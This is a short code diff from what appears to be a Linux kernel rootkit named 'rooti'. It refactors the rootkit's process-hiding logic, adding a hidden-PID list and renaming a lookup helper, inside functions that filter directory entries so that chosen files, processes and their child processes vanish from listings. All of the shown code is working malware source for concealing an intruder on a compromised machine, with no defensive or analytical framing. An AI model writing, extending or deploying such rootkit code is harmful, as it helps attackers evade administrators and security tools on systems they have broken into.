@@ -7,6 +7,8 @@
 #include "../../utils.h"
 #include "../../config.h"
 
+LIST_HEAD(rooti_hidden_pids);
+
 static bool rooti_should_hide_file_by_name(struct linux_dirent64 *record)
 {
     for (int i = 0; i < ROOTI_HIDDEN_FILES_COUNT; i++) {
@@ -69,7 +71,7 @@ static bool rooti_should_hide_proc(struct linux_dirent64 *record)
         return false;
 
 #ifndef ROOTI_HIDE_CHILD_PROCS
-    return rooti_pid_list_contains(pid, &rooti_hidden_pids);
+    return rooti_pid_exists(&rooti_hidden_pids, pid);
 #else
     struct pid *pid_struct;
     struct task_struct *task;
@@ -89,7 +91,7 @@ static bool rooti_should_hide_proc(struct linux_dirent64 *record)
     }
 
     while (task != &init_task) {
-        if (rooti_pid_list_contains(task->pid, &rooti_hidden_pids)) {
+        if (rooti_pid_exists(&rooti_hidden_pids, task->pid)) {
             rcu_read_unlock();
             return true;
         }
